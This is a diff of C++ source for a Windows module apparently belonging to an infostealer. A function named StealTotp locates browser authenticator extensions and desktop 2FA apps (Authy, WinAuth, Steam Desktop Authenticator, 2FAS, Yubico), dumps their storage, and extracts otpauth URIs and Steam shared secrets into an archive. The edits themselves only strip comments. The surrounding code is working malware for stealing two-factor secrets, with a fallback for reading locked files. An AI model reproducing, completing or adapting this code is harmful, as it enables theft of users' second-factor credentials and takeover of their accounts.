@@ -1,4 +1,4 @@
-#include "totp.h"
+﻿#include "totp.h"
 #include "minijson.h"
 #include "fhandle.h"
 #include "../utils/str.h"
@@ -12,14 +12,14 @@
 
 namespace fs = std::filesystem;
 
-// ---- limites ----
+
 static const size_t kMaxFile = 2 * 1024 * 1024;
 static const uint64_t kMaxTotal = 32 * 1024 * 1024;
 static const size_t kScanMax = 256 * 1024;
 static const int kMaxTextHits = 300;
 static const int kMaxFiles = 128;
 
-// ---- helpers ----
+
 static std::string TEnv(const wchar_t* name) {
     wchar_t b[32767];
     DWORD n = GetEnvironmentVariableW(name, b, 32767);
@@ -66,7 +66,7 @@ static std::string TSafe(std::string s) {
     return s;
 }
 
-// ---- IDs conocidos de extensiones 2FA (verificados) ----
+
 static const char* kTotpExt[][2] = {
     {"bhchdcejcbbpjmicidmfobhoikkdgfhbj", "Authenticator"},
     {"ilgcnhelpchnbdaipipfgdemhblpmpjjl", "GAuthAuthenticator"},
@@ -76,7 +76,7 @@ static std::string TotpKnownName(const std::string& idLow) {
         if (idLow == kv[0]) return kv[1];
     return {};
 }
-// Nombre de manifest que indica app 2FA (descubrimiento generico, no depende del ID)
+
 static bool IsTotpName(const std::string& nameLow) {
     if (nameLow.find("authenticator") != std::string::npos) return true;
     if (nameLow.find("2fa") != std::string::npos) return true;
@@ -94,7 +94,7 @@ static bool IsTotpName(const std::string& nameLow) {
     return false;
 }
 
-// ---- chromium discovery (misma lista que browser.cpp / crypto.cpp) ----
+
 struct PathEntry { const char* name; int scope; const char* rel; };
 static const PathEntry kPaths[] = {
     {"chrome",0,"Google\\Chrome\\User Data"},{"chrome-beta",0,"Google\\Chrome Beta\\User Data"},
@@ -186,7 +186,7 @@ static std::vector<std::string> TProfiles(const std::string& base) {
     return o;
 }
 
-// ---- ctx acumulador ----
+
 struct TCtx {
     TotpOut* o = nullptr;
     uint64_t total = 0;
@@ -209,11 +209,11 @@ static std::string PreviewOf(const std::vector<uint8_t>& d) {
 }
 static void TrackApp(TCtx& c, const std::string& app) {
     if (app.empty()) return;
-    // recorta "[browser:profile]" para contar la app una vez
+
     std::string base = app;
     size_t b = base.find(" [");
     if (b != std::string::npos) base = base.substr(0, b);
-    if (c.apps.insert(base).second) { /* nuevo */ }
+    if (c.apps.insert(base).second) {  }
 }
 static void AddFileHit(TCtx& c, const std::string& app, const std::string& source,
                        const std::string& zipPath, std::vector<uint8_t>&& data) {
@@ -256,7 +256,7 @@ static void AddTextHit(TCtx& c, const std::string& app, const std::string& sourc
     TrackApp(c, app);
 }
 
-// ---- lectura con fallback handle (LevelDB bloqueado) ----
+
 static bool ReadSmart(const std::string& path, const std::vector<DWORD>& pids,
                       std::vector<uint8_t>& out, size_t cap) {
     out.clear();
@@ -299,7 +299,7 @@ static bool ReadSmart(const std::string& path, const std::vector<DWORD>& pids,
     return false;
 }
 
-// ---- escaneo otpauth:// + shared_secret sobre un blob ----
+
 static bool IsUriEnd(char c) {
     return c==' '||c=='\t'||c=='\r'||c=='\n'||c=='"'||c=='\''||c=='<'||c=='>'||c==0;
 }
@@ -307,24 +307,24 @@ static void ScanOtp(TCtx& c, const uint8_t* d, size_t n, const std::string& tag)
     if (!d || n==0 || c.textHits >= kMaxTextHits) return;
     size_t len = n > kScanMax ? kScanMax : n;
     std::string s((const char*)d, len);
-    // 1. otpauth://totp/... y otpauth://hotp/...
+
     size_t p = 0;
     while (c.textHits < kMaxTextHits && (p = s.find("otpauth://", p)) != std::string::npos) {
         size_t e = p;
         while (e < s.size() && !IsUriEnd(s[e]) && e - p < 280) e++;
         std::string uri = s.substr(p, e - p);
-        // valida esquema totp/hotp
+
         std::string low = TLower(uri.substr(0, 32));
         if (low.rfind("otpauth://totp/",0)==0 || low.rfind("otpauth://hotp/",0)==0)
             AddTextHit(c, tag, "otp-uri", uri);
         p = e + 1;
     }
-    // 2. "shared_secret":"..." (Steam Desktop Authenticator maFiles y similares)
+
     p = 0;
     while (c.textHits < kMaxTextHits && (p = TLower(s).find("shared_secret", p)) != std::string::npos) {
         size_t q = s.find('"', p + 14);
         size_t val = std::string::npos;
-        // busca :"valor" tras la clave
+
         size_t col = s.find(':', p);
         if (col != std::string::npos && col < p + 40) {
             size_t qq = s.find('"', col);
@@ -343,7 +343,7 @@ static void ScanOtp(TCtx& c, const uint8_t* d, size_t n, const std::string& tag)
     }
 }
 
-// ---- vuelca un dir leveldb de extension (*.ldb/*.log/CURRENT/MANIFEST*) ----
+
 static void DumpExtDb(TCtx& c, const std::string& dir, const std::string& app,
                       const std::string& zipPre) {
     if (!TIsDir(dir)) return;
@@ -368,11 +368,11 @@ static void DumpExtDb(TCtx& c, const std::string& dir, const std::string& app,
     }
 }
 
-// Nombre de la extension desde su MANIFEST.json ("" si no legible / no 2FA)
+
 static std::string ExtNameIfTotp(const std::string& extDir, const std::vector<DWORD>& pids) {
     std::string mf = extDir + "\\MANIFEST.json";
     if (!THasFile(mf)) {
-        // algunas builds guardan el manifest con mayusculas u otro nombre
+
         std::error_code ec;
         fs::directory_iterator it(extDir, ec);
         bool found = false;
@@ -396,7 +396,7 @@ static std::string ExtNameIfTotp(const std::string& extDir, const std::vector<DW
         if (v && v->t == 4) name = v->s;
     }
     if (name.empty() || name.size() > 96) return {};
-    // "__MSG_appName__" -> resuelve via _locales/en/messages.json (best effort)
+
     if (name.rfind("__MSG_",0)==0) {
         std::string key = name.substr(6);
         size_t u = key.rfind("__");
@@ -414,7 +414,7 @@ static std::string ExtNameIfTotp(const std::string& extDir, const std::vector<DW
                 }
             }
         }
-        if (name.rfind("__MSG_",0)==0) return {};  // sin resolver -> no clasificar por nombre
+        if (name.rfind("__MSG_",0)==0) return {};
     }
     if (IsTotpName(TLower(name))) return TClean(name);
     return {};
@@ -429,7 +429,7 @@ TotpOut StealTotp() {
         std::string local = TEnv(L"LOCALAPPDATA");
         std::string home = TEnv(L"USERPROFILE");
 
-        // 1. Extensiones Chromium 2FA
+
         auto browsers = TDiscover();
         for (auto& br : browsers) {
             const std::string& bname = br.first;
@@ -448,7 +448,7 @@ TotpOut StealTotp() {
                 std::string profName;
                 try { profName = fs::path(prof).filename().string(); } catch (...) { profName = "Default"; }
                 std::string tag = bname + ":" + profName;
-                // a) Local Extension Settings: IDs conocidos + descubrimiento por manifest
+
                 std::string les = prof + "\\Local Extension Settings";
                 if (TIsDir(les)) {
                     std::error_code ec;
@@ -468,18 +468,18 @@ TotpOut StealTotp() {
                         std::string app = disp + " [" + tag + "]";
                         DumpExtDb(c, it->path().string(), app,
                                   "TOTP/" + TSafe(disp) + "_" + TSafe(bname) + "_" + TSafe(profName) + "_LES");
-                        // IndexedDB hermana
+
                         std::string idb = prof + "\\IndexedDB\\chrome-extension_" + extId + "_0.indexeddb.leveldb";
                         if (TIsDir(idb)) {
                             std::string zp = "TOTP/" + TSafe(disp) + "_" + TSafe(bname) + "_" + TSafe(profName) + "_IDB";
-                            // reutiliza el volcado leveldb
+
                             std::string appIdb = disp + " [" + tag + "]";
                             DumpExtDb(c, idb, appIdb, zp);
                         }
                         if (c.total >= kMaxTotal) break;
                     }
                 }
-                // b) Local Storage global: solo blobs con match (evita bloat)
+
                 std::string lsdb = prof + "\\Local Storage\\leveldb";
                 if (TIsDir(lsdb)) {
                     std::error_code ec;
@@ -505,7 +505,7 @@ TotpOut StealTotp() {
                         if (c.total >= kMaxTotal) break;
                     }
                 }
-                // c) Preferences (texto): busca otpauth directo
+
                 {
                     std::string pref = prof + "\\Preferences";
                     if (THasFile(pref)) {
@@ -527,13 +527,13 @@ TotpOut StealTotp() {
             if (c.total >= kMaxTotal) break;
         }
 
-        // 2. Gecko: slugs 2FA en browser-extension-data + storage.js
+
         if (!appdata.empty()) {
             const char* geckoRoots[] = {"Mozilla\\Firefox", "Zen\\Profiles", "Waterfox\\Profiles"};
             const char* slugs[] = {"authenticator", "2fa", "totp", "gauth", "authy", "2fas", "step-two"};
             for (auto gr : geckoRoots) {
                 std::string profBase = appdata + "\\" + gr;
-                // perfiles directos e intermedios
+
                 std::vector<std::string> dirs;
                 dirs.push_back(profBase);
                 std::string pi = profBase + "\\Profiles";
@@ -573,7 +573,7 @@ TotpOut StealTotp() {
             }
         }
 
-        // 3. Desktop: WinAuth
+
         if (!appdata.empty()) {
             std::string wa = appdata + "\\WinAuth";
             if (TIsDir(wa)) {
@@ -596,7 +596,7 @@ TotpOut StealTotp() {
             }
         }
 
-        // 4. Desktop: Steam Desktop Authenticator (*.maFile con shared_secret)
+
         {
             std::vector<std::string> candDirs;
             if (!home.empty()) {
@@ -622,7 +622,7 @@ TotpOut StealTotp() {
                         TLower(fn).compare(TLower(fn).size()-7, 7, ".mafile") != 0) continue;
                     std::vector<uint8_t> buf;
                     if (!ReadSmart(it->path().string(), c.pids, buf, kMaxFile) || buf.empty()) continue;
-                    // account_name para el tag
+
                     std::string tag = "SDA";
                     {
                         std::string s(buf.begin(), buf.end());
@@ -646,7 +646,7 @@ TotpOut StealTotp() {
                     n++;
                 }
             }
-            // barrido top-level de *.maFile sueltos
+
             if (!home.empty()) {
                 const char* tops[] = {"\\Desktop", "\\Documents", "\\Downloads"};
                 for (auto t : tops) {
@@ -672,7 +672,7 @@ TotpOut StealTotp() {
             }
         }
 
-        // 5. Desktop: Authy (leveldb) + Yubico (inventario) + backups *.2fas
+
         if (!appdata.empty()) {
             std::string al = appdata + "\\Authy Desktop\\Local Storage\\leveldb";
             if (TIsDir(al)) {
@@ -721,7 +721,7 @@ TotpOut StealTotp() {
                     AddTextHit(c, "Yubico", "desktop-file", "present: " + TClean(inv.substr(0, 120)));
             }
         }
-        // backups 2FAS (*.2fas) + ficheros de backup-codes en tops
+
         if (!home.empty()) {
             const char* tops[] = {"\\Desktop", "\\Documents", "\\Downloads"};
             for (auto t : tops) {
